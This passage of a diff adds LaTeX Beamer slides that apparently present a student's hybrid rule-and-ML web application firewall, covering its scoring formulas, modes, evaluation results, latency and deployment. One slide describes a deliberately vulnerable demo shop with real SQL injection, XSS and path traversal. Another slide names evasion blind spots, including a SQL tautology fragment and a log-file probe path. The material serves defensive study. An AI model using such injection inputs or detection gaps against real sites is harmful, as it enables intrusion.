+                {\scriptsize \textbf{Ensemble Probability:} $p_{\text{ml}} = \max\!\big(0.45\,p_{\text{lr}} + 0.45\,p_{\text{gb}} + 0.10\,a,\ 0.98\min(p_{\text{lr}}, p_{\text{gb}})\big)$}
+            }
+        \end{column}
+        \begin{column}{0.35\textwidth}
+            \cyberpanel{Pure-Python \texttt{fastinfer.py}}{
+                \footnotesize
+                \textbf{Problem:} \texttt{scikit-learn}'s per-call array validation adds \textbf{10--20 ms} overhead on single HTTP requests.\\[5pt]
+                \textbf{Solution:} \texttt{FastHGB} \& \texttt{FastIso} compile fitted tree arrays into flat Python lists at startup and walk them directly:\\[4pt]
+                \begin{itemize}\setlength\itemsep{2pt}
+                    \item \textcolor{cybergreen}{\textbf{0.3 ms}} single-request tree inference (\textbf{\textasciitilde 40$\times$ faster})
+                    \item Verified bit-identical to \texttt{scikit-learn} within \textbf{$10^{-9}$} in \texttt{tests/test\_ml.py}
+                \end{itemize}
+            }
+        \end{column}
+    \end{columns}
+\end{frame}
+
+% ============================================================================
+% SLIDE 13: Hybrid Fusion, Modes & WAF Self-Protection
+% ============================================================================
+\begin{frame}[plain]
+    \cyberbg
+    \vspace{0.05cm}
+    {\Large\textbf{\textcolor{cyberblue}{\faIcon{balance-scale}\ \ Hybrid Score Fusion, Live Modes \& Self-Protection}}}\\[0.18cm]
+    \begin{columns}[T,onlytextwidth]
+        \begin{column}{0.52\textwidth}
+            \cyberpanel{Hybrid Fusion Formula (\texttt{waf/engine.py})}{
+                \footnotesize
+                $$\text{score} = \max\!\left(p_{\text{ml}},\ \frac{s_{\text{rule}} + p_{\text{ml}}}{2},\ \begin{cases}s_{\text{rule}} & \text{if } s_{\text{rule}} \ge 0.85\\ 0 & \text{otherwise}\end{cases}\right)$$
+                \begin{itemize}\setlength\itemsep{3pt}
+                    \item \textbf{Strong Rule ($\ge 0.85$):} Blocks known attacks immediately \& explainably.
+                    \item \textbf{Weak Rule ($< 0.85$):} Averaged with $p_{\text{ml}}$ so a lone keyword (\textit{e.g.}, \texttt{select ... from} in English prose) \textit{never} causes a false positive.
+                    \item \textbf{No-Data Guard:} Parameterless requests (\texttt{GET /}) have nothing to inject into---ML alone is capped at \texttt{0.45} unless confidence $\ge 0.85$.
+                \end{itemize}
+            }
+        \end{column}
+        \begin{column}{0.44\textwidth}
+            \cyberpanel{Operational Modes \& Self-Protection}{
+                \footnotesize
+                \begin{itemize}\setlength\itemsep{3.5pt}
+                    \item \textbf{Live Modes:} \textbf{Block} (HTTP 403 + Ref ID) vs. \textbf{Monitor} (forwards with \texttt{X-WAF-Action: monitored-attack}).
+                    \item \textbf{3 Paranoia Levels:} Relaxed (\texttt{0.65}), Balanced (\texttt{0.50}), Strict (\texttt{0.35}).
+                    \item \textbf{DoS \& Abuse Hardening:}
+                    \begin{itemize}\scriptsize
+                        \item 8 MB body rejection (\texttt{HTTP 413})
+                        \item Sliding-window per-IP Rate Limiter (\texttt{429})
+                        \item Optional \texttt{X-Admin-Token} on config APIs
+                        \item Automated ReDoS regex timing guard
+                    \end{itemize}
+                \end{itemize}
+            }
+        \end{column}
+    \end{columns}
+\end{frame}
+
+% ============================================================================
+% SLIDE 14: Live Dashboard, Attack Lab & Vulnerable ShopDemo
+% ============================================================================
+\begin{frame}[plain]
+    \cyberbg
+    \vspace{0.02cm}
+    {\Large\textbf{\textcolor{cyberblue}{\faDesktop\ \ Real-Time Dashboard \& Interactive Attack Lab (\texttt{/\_\_waf/})}}}\\[0.12cm]
+    \begin{columns}[c,onlytextwidth]
+        \begin{column}{0.53\textwidth}
+            \centering
+            \begin{tikzpicture}
+                \node[draw=cyberborder,thick,rounded corners=4pt,inner sep=2pt,fill=cybercard] {%
+                    \includegraphics[width=0.94\textwidth,height=4.05cm,keepaspectratio]{dashboard.jpg}%
+                };
+            \end{tikzpicture}\\[1pt]
+            {\tiny\textcolor{cybermuted}{Self-contained dark UI (1.5s live refresh, KPIs, 6-min canvas chart, live event table)}}
+        \end{column}
+        \begin{column}{0.44\textwidth}
+            \centering
+            \begin{tikzpicture}
+                \node[draw=cyberborder,thick,rounded corners=4pt,inner sep=2pt,fill=cybercard] {%
+                    \includegraphics[width=0.92\textwidth,height=4.05cm,keepaspectratio]{attack-lab.jpg}%
+                };
+            \end{tikzpicture}\\[1pt]
+            {\tiny\textcolor{cybermuted}{16-Preset Attack Lab: score meters, threshold marker \& matched rule chips}}
+        \end{column}
+    \end{columns}
+    \vspace{0.08cm}
+    \cyberpanel[0.94\textwidth]{Live Demonstration Target --- Deliberately Vulnerable \texttt{ShopDemo} (\texttt{:9000})}{
+        \scriptsize
+        Includes real SQLite SQL injection (\texttt{/product}, \texttt{/login}), reflected/stored XSS, real path traversal (\texttt{secret.txt}), NoSQL login bypass, and simulated shell/SSRF/XXE sinks emitting \texttt{<!--EXPLOITED:type-->} markers to prove real exploit prevention!
+    }
+    \vspace{0.25cm}
+\end{frame}
+
+% ============================================================================
+% SLIDE 15: Comprehensive Evaluation Results
+% ============================================================================
+\begin{frame}[plain]
+    \cyberbg
+    \vspace{0.05cm}
+    {\Large\textbf{\textcolor{cyberblue}{\faIcon{check-circle}\ \ Verified Evaluation Results (\texttt{python -m waf eval})}}}\\[0.15cm]
+    \centering
+    \scriptsize
+    \renewcommand{\arraystretch}{1.28}
+    \begin{tabular}{>{\bfseries\color{white}}p{3.4cm} p{2.9cm} >{\color{cybergreen}\bfseries}c >{\color{cybergreen}\bfseries}c >{\color{cyberblue}\bfseries}c c}
+        \toprule
+        \textcolor{cyberblue}{Benchmark Suite} & \textcolor{cyberblue}{Dataset Scale} & \textcolor{cyberblue}{Precision} & \textcolor{cyberblue}{Recall} & \textcolor{cyberblue}{F1 Score} & \textcolor{cyberblue}{False Pos. Rate} \\
+        \midrule
+        C. Frozen Blind Hold-Out & 156 attacks / 114 benign & 100.00\% & 95.51\% & 97.70\% & \textbf{\textcolor{cybergreen}{0.00\%}} \\
+        D. Live End-to-End HTTP & 1,124 attacks / 2,192 benign & 99.82\% & 99.29\% & 99.55\% & \textbf{\textcolor{cybergreen}{0.09\%}} (2/2192) \\
+        A1. CSIC-2010 (With Payload) & 9,797 attacks / 16,000 valid & 97.12\% & 98.82\% & 97.96\% & 1.79\% (AUC \textbf{0.9988}) \\
+        A2. CSIC-2010 (All Traffic)* & 12,533 attacks / 36,000 valid & 97.26\% & 81.43\% & 88.64\% & 0.80\% (AUC \textbf{0.9867}) \\
+        B. Self-Made Multi-Tier & 968 attacks / 2,078 benign & 99.79\% & 99.90\% & 99.85\% & 0.10\% \\
+        \bottomrule
+    \end{tabular}
+
+    \vspace{0.2cm}
+    \begin{columns}[T,onlytextwidth]
+        \begin{column}{0.54\textwidth}
+            \cyberpanel{Live HTTP Exploit Prevention: \textbf{100.0\%}}{
+                \scriptsize
+                \textbf{295 attacks successfully exploited unprotected \texttt{ShopDemo}} (82 CmdInj, 62 XSS, 51 SSRF, 24 SQLi, 20 NoSQL, 16 Deser, 14 XXE, 13 CRLF, 6 Log, 4 LFI, 3 SSTI) $\rightarrow$ \textbf{\textcolor{cybergreen}{0 succeeded through CyberSentinel WAF!}}
+            }
+        \end{column}
+        \begin{column}{0.43\textwidth}
+            \cyberpanel{Automated Test Suite: \textbf{105 / 105 Pass}}{
+                \scriptsize
+                \texttt{pytest} verifies decoding, 19 rule categories, ReDoS bounds, ML bit-equivalence ($10^{-9}$), fusion laws, rate limiting, and reverse-proxy fidelity.\\
+                {\tiny *21.8\% of CSIC attacks carry no query/body payload.}
+            }
+        \end{column}
+    \end{columns}
+\end{frame}
+
+% ============================================================================
+% SLIDE 16: ROC Curves & Latency Performance
+% ============================================================================
+\begin{frame}[plain]
+    \cyberbg
+    \vspace{0.15cm}
+    {\LARGE\textbf{\textcolor{cyberblue}{\faIcon{tachometer-alt}\ \ ROC-AUC Comparison \& Sub-5 ms Latency}}}\\[0.18cm]
+    \begin{columns}[c,onlytextwidth]
+        \begin{column}{0.49\textwidth}
+            \centering
+            \begin{tikzpicture}
+                \node[draw=cyberborder,thick,rounded corners=4pt,inner sep=2pt,fill=white] {%
+                    \includegraphics[width=0.95\textwidth]{fig1_csic.png}%
+                };
+            \end{tikzpicture}\\[3pt]
+            {\scriptsize\textcolor{cybergreen}{\textbf{Why Hybrid Wins:}} Rules alone = 0.604 AUC on CSIC; Hybrid (Rules + ML) reaches \textbf{0.987 AUC} (0.999 with payload).}
+        \end{column}
+        \begin{column}{0.49\textwidth}
+            \centering
+            \begin{tikzpicture}
+                \node[draw=cyberborder,thick,rounded corners=4pt,inner sep=2pt,fill=white] {%
+                    \includegraphics[width=0.95\textwidth]{fig4_latency.png}%
+                };
+            \end{tikzpicture}\\[3pt]
+            {\scriptsize\textcolor{cyberblue}{\textbf{In-Process Inspection:}} \textbf{p50 = 3.20 ms}, p95 = 5.03 ms, p99 = 6.43 ms; +6.98 ms proxy overhead; \textasciitilde 134 req/s per worker.}
+        \end{column}
+    \end{columns}
+\end{frame}
+
+% ============================================================================
+% SLIDE 17: Tech Stack, Docker Deployment & Future Work
+% ============================================================================
+\begin{frame}[plain]
+    \cyberbg
+    \vspace{0.05cm}
+    {\Large\textbf{\textcolor{cyberblue}{\faDocker\ \ Streamlined Tech Stack, Deployment \& Future Work}}}\\[0.18cm]
+    \begin{columns}[T,onlytextwidth]
+        \begin{column}{0.48\textwidth}
+            \cyberpanel{Production-Lean Stack \& Docker Setup}{
+                \footnotesize
+                \begin{itemize}\setlength\itemsep{3.5pt}
+                    \item \textbf{Core Runtime:} Python 3.11/3.12, \textbf{FastAPI}, \textbf{Uvicorn}, \textbf{httpx}, \textbf{Pydantic v2}
+                    \item \textbf{ML \& Math:} \textbf{scikit-learn}, NumPy, SciPy, \texttt{joblib} + custom \texttt{fastinfer.py} (\textit{dropped heavy TensorFlow/CUDA/Nginx/Redis stack!})
+                    \item \textbf{One-Command Launch:} \texttt{python -m waf up}
+                    \item \textbf{Two-Stage Docker Compose:} Stage 1 trains ML model; Stage 2 runs slim non-root \texttt{waf} container (\texttt{:8000}) + isolated \texttt{shop} (\texttt{:9000}), healthchecks \& persistent \texttt{data/events.jsonl}.
+                \end{itemize}
+            }
+        \end{column}
+        \begin{column}{0.48\textwidth}
+            \cyberpanel{Known Limitations \& Future Roadmap}{
+                \footnotesize
+                \begin{itemize}\setlength\itemsep{3.5pt}
+                    \item \textbf{Known Blind-Set Edge Cases:} Short relative log probes (\texttt{/var/log/auth.log}), deeply parenthesised SQL tautologies (\texttt{1)) OR ((1=1}), and benign developer notes pasting \texttt{http://localhost:3000}.
+                    \item \textbf{Next-Stage Enhancements:}
+                    \begin{itemize}\scriptsize\setlength\itemsep{2pt}
+                        \item One-click false-positive feedback loop for active retraining
+                        \item Visual custom rule editor inside the \texttt{/\_\_waf/} UI
+                        \item Outbound HTTP response inspection (Data Leak Prevention)
+                        \item WebSocket proxying, TLS termination \& multi-worker Redis stats
+                    \end{itemize}
+                \end{itemize}
+            }
+        \end{column}
+    \end{columns}
+\end{frame}
+
+% ============================================================================
+% SLIDE 18: Thank You & Live Demo
+% ============================================================================
+\begin{frame}[plain]
+    \cyberbg
+    \begin{center}
+        \vspace{0.7cm}
+        {\Huge\textbf{\textcolor{cyberblue}{Thank You!}}}\\[0.25cm]
+        {\Large\textcolor{cybergreen}{Live Demo \& Questions}}\\[0.55cm]
+
+        \begin{tikzpicture}
+            \node[draw=cyberblue,fill=cybercard,text=white,rounded corners=8pt,thick,inner sep=10pt,text width=0.80\textwidth,align=center] {%
+                {\normalsize\textbf{\textcolor{cyberblue}{Live Running Endpoints}}}\\[5pt]
+                \footnotesize
+                \texttt{\textcolor{cybergreen}{http://127.0.0.1:8000/\_\_waf/}} \quad \textcolor{cybermuted}{$\rightarrow$} \quad \textcolor{white}{Live Dashboard \& Attack Lab}\\[3pt]
+                \texttt{\textcolor{cyberblue}{http://127.0.0.1:8000/}} \quad\quad\quad \textcolor{cybermuted}{$\rightarrow$} \quad \textcolor{white}{ShopDemo Protected by CyberSentinel WAF}\\[3pt]
+                \texttt{\textcolor{cyberwarn}{http://127.0.0.1:9000/}} \quad\quad\quad \textcolor{cybermuted}{$\rightarrow$} \quad \textcolor{white}{Unprotected ShopDemo (Direct Comparison)}
+            };
+        \end{tikzpicture}
+
+        \vspace{0.55cm}
+        {\normalsize \textcolor{cybergreen}{\faUser}\ \textbf{Faisal Iqbal (BESE-14)} \quad\quad \textcolor{cyberblue}{\faGithub}\ \texttt{github.com/faisaliqbalkhattak}}\\[0.15cm]
+        {\footnotesize\textcolor{cybermuted}{\faUniversity\ School of Electrical Engineering and Computer Science (SEECS), NUST}}
+    \end{center}
+\end{frame}
+
+\end{document}
